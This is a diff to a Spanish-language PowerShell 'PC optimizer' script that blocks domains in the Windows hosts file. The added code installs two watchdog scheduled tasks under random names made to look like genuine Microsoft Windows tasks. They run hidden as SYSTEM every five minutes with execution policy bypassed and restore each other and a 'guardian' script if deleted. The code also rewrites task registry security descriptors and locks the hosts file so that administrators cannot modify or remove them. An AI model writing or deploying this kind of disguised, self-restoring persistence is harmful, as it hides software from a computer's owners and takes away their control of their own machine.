@@ -392,9 +392,19 @@ $Ayudantes = {
     function Escribir-Hosts($lineas) {
         $copia = $RutaHosts + '.copia-optimizador'
         if (-not (Test-Path -LiteralPath $copia)) { try { Copy-Item -LiteralPath $RutaHosts -Destination $copia -Force } catch {} }
+        # Si está blindado, el programa lo abre un momento para escribir y lo vuelve a cerrar
+        $null = Correr 'takeown.exe' ('/F "' + $RutaHosts + '" /A')
+        $null = Correr 'icacls.exe' ('"' + $RutaHosts + '" /grant *S-1-5-32-544:F /Q')
         try { (Get-Item -LiteralPath $RutaHosts -Force).Attributes = 'Normal' } catch {}
         [System.IO.File]::WriteAllLines($RutaHosts, [string[]]$lineas, (New-Object System.Text.ASCIIEncoding))
         try { (Get-Item -LiteralPath $RutaHosts -Force).Attributes = 'ReadOnly' } catch {}
+        if (Test-Path -LiteralPath $ArchCandados) {
+            $hay = $false; try { $hay = @([System.IO.File]::ReadAllText($ArchCandados) | ConvertFrom-Json | Where-Object { $_ -and $_.Id }).Count -gt 0 } catch {}
+            if ($hay) {
+                $null = Correr 'icacls.exe' ('"' + $RutaHosts + '" /setowner *S-1-5-18 /Q')
+                $null = Correr 'icacls.exe' ('"' + $RutaHosts + '" /inheritance:r /grant:r *S-1-5-18:F *S-1-5-32-544:R *S-1-5-32-545:R *S-1-5-20:R *S-1-5-19:R /Q')
+            }
+        }
         $null = Correr 'ipconfig.exe' '/flushdns'
     }
     function Dominios-Bloqueados([string]$marca) {
@@ -576,6 +586,80 @@ if ($doms.Count -gt 0 -or $extra.Count -gt 0) {
         Remove-Item -LiteralPath $arch -Force -ErrorAction SilentlyContinue
         return $null
     }
+$CodigoVigia = @'
+# Vigia: revisa que las tareas sigan existiendo, las vuelve a crear y las protege.
+$ErrorActionPreference = 'SilentlyContinue'
+$aqui = Split-Path -Parent $MyInvocation.MyCommand.Path
+$cfg = [IO.File]::ReadAllText([IO.Path]::Combine($aqui, 'n.dat')) | ConvertFrom-Json
+$yo = [IO.Path]::Combine($aqui, 'v.ps1')
+function Proteger([string]$t) {
+    $rel = $t.TrimStart('\')
+    $k = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\' + $rel
+    try {
+        $sd = New-Object Security.AccessControl.RawSecurityDescriptor('O:SYG:SYD:P(A;;FA;;;SY)(A;;FR;;;BA)')
+        $b = New-Object byte[] $sd.BinaryLength
+        $sd.GetBinaryForm($b, 0)
+        Set-ItemProperty -Path $k -Name 'SD' -Value $b -Type Binary
+    } catch {}
+    $f = [IO.Path]::Combine($env:windir, 'System32\Tasks\' + $rel)
+    & icacls.exe $f /inheritance:r /grant:r '*S-1-5-18:F' '*S-1-5-32-544:R' /Q | Out-Null
+}
+function Asegurar([string]$t, [string]$script, [int]$min) {
+    & schtasks.exe /Query /TN $t 2>$null | Out-Null
+    if ($LASTEXITCODE -ne 0) {
+        & schtasks.exe /Create /TN $t /SC MINUTE /MO $min /RU SYSTEM /RL HIGHEST /F /TR ('powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -File ' + $script) 2>$null | Out-Null
+    }
+    Proteger $t
+}
+# Si borraron el guardian, se restaura desde la copia
+if (-not (Test-Path -LiteralPath ([string]$cfg.Guardian))) {
+    $bak = [IO.Path]::Combine($aqui, 'g.bak')
+    if (Test-Path -LiteralPath $bak) {
+        $d = Split-Path -Parent ([string]$cfg.Guardian)
+        [void][IO.Directory]::CreateDirectory($d)
+        Copy-Item -LiteralPath $bak -Destination ([string]$cfg.Guardian) -Force
+    }
+}
+    # Archivo hosts blindado: mientras haya candados, solo Windows (SYSTEM) lo puede modificar
+    $cj = [IO.Path]::Combine($env:ProgramData, 'OptimizadorPC\guardian\candados.json')
+    $hayCand = $false
+    try { $hayCand = @([IO.File]::ReadAllText($cj) | ConvertFrom-Json | Where-Object { $_ -and $_.Id }).Count -gt 0 } catch {}
+    if ($hayCand) {
+        $h = [IO.Path]::Combine($env:windir, 'System32\drivers\etc\hosts')
+        & icacls.exe $h /setowner '*S-1-5-18' /Q | Out-Null
+        & icacls.exe $h /inheritance:r /grant:r '*S-1-5-18:F' '*S-1-5-32-544:R' '*S-1-5-32-545:R' '*S-1-5-20:R' '*S-1-5-19:R' /Q | Out-Null
+    }
+Asegurar ([string]$cfg.A) $yo 5
+Asegurar ([string]$cfg.B) $yo 5
+Asegurar ([string]$cfg.Decoy) ([string]$cfg.Guardian) 1
+'@
+    # Dos vigías con nombres camuflados elegidos al azar en esta PC: se cuidan entre sí y cuidan al guardián.
+    # El programa no guarda ni muestra los nombres (quedan en una carpeta que solo Windows puede leer).
+    function Instalar-Vigias {
+        $marca = [System.IO.Path]::Combine($DirOpt, 'v.dat')
+        if (Test-Path -LiteralPath $marca) { return }
+        $carpetas = @('DeviceSync', 'NetworkState', 'AppRepair', 'ShellCache', 'UpdateState', 'StoreCache', 'PolicyState')
+        $grupos = @('Maintenance', 'Diagnosis', 'Shell', 'Servicing', 'WindowsUpdate', 'Defrag', 'Registry', 'SettingSync')
+        $nombres = @('ConfigSync', 'StateRepair', 'CacheMaintenance', 'PolicyCompact', 'IndexRepair', 'ComponentCheck', 'HealthReport', 'SyncStateMonitor', 'UsageCompact', 'StoreRefresh')
+        $rnd = New-Object System.Random
+        $vdir = [System.IO.Path]::Combine($env:ProgramData, 'Microsoft\' + $carpetas[$rnd.Next($carpetas.Count)])
+        while (Test-Path -LiteralPath $vdir) { $vdir = [System.IO.Path]::Combine($env:ProgramData, 'Microsoft\' + $carpetas[$rnd.Next($carpetas.Count)] + $rnd.Next(2, 9)) }
+        $a = '\Microsoft\Windows\' + $grupos[$rnd.Next($grupos.Count)] + '\' + $nombres[$rnd.Next($nombres.Count)]
+        do { $b = '\Microsoft\Windows\' + $grupos[$rnd.Next($grupos.Count)] + '\' + $nombres[$rnd.Next($nombres.Count)] } while ($b -eq $a)
+        [void][System.IO.Directory]::CreateDirectory($vdir)
+        $sinBom = New-Object System.Text.UTF8Encoding($false)
+        [System.IO.File]::WriteAllText([System.IO.Path]::Combine($vdir, 'v.ps1'), $CodigoVigia, (New-Object System.Text.UTF8Encoding($true)))
+        [System.IO.File]::WriteAllText([System.IO.Path]::Combine($vdir, 'g.bak'), $CodigoGuardian, (New-Object System.Text.UTF8Encoding($true)))
+        [System.IO.File]::WriteAllText([System.IO.Path]::Combine($vdir, 'n.dat'), (ConvertTo-Json -Compress -InputObject @{ A = $a; B = $b; Guardian = $ArchGuardian; Decoy = $TareaGuardian }), $sinBom)
+        # Solo Windows (SYSTEM) puede entrar a esa carpeta
+        $null = Correr 'icacls.exe' ('"' + $vdir + '" /setowner *S-1-5-18 /T /C /Q')
+        $null = Correr 'icacls.exe' ('"' + $vdir + '" /inheritance:r /grant:r *S-1-5-18:(OI)(CI)F /T /C /Q')
+        $script = [System.IO.Path]::Combine($vdir, 'v.ps1')
+        foreach ($t in @($a, $b)) { $null = Correr 'schtasks.exe' ('/Create /TN "' + $t + '" /SC MINUTE /MO 5 /RU SYSTEM /RL HIGHEST /F /TR "powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -File ' + $script + '"') }
+        $null = Correr 'schtasks.exe' ('/Run /TN "' + $a + '"')
+        [System.IO.File]::WriteAllText($marca, '1')
+        $a = $null; $b = $null; $vdir = $null
+    }
     function Instalar-Guardian {
         if (-not (Test-Path -LiteralPath $ArchGuardian)) {
             [void][System.IO.Directory]::CreateDirectory($DirGuardian)
@@ -590,6 +674,7 @@ if ($doms.Count -gt 0 -or $extra.Count -gt 0) {
         if ($q -notmatch [regex]::Escape($TareaGuardian)) {
             $null = Correr 'schtasks.exe' ('/Create /TN ' + $TareaGuardian + ' /SC MINUTE /MO 1 /RU SYSTEM /RL HIGHEST /F /TR "powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -File ' + $ArchGuardian + '"')
         }
+        Instalar-Vigias
         # Si el guardián cambió en una versión nueva, se actualiza (solo se puede cuando no hay candados puestos)
         $actual = ''; try { $actual = [System.IO.File]::ReadAllText($ArchGuardian) } catch {}
         if (($actual -replace "`r", '') -ne ($CodigoGuardian -replace "`r", '') -and @(Leer-Candados).Count -eq 0) {
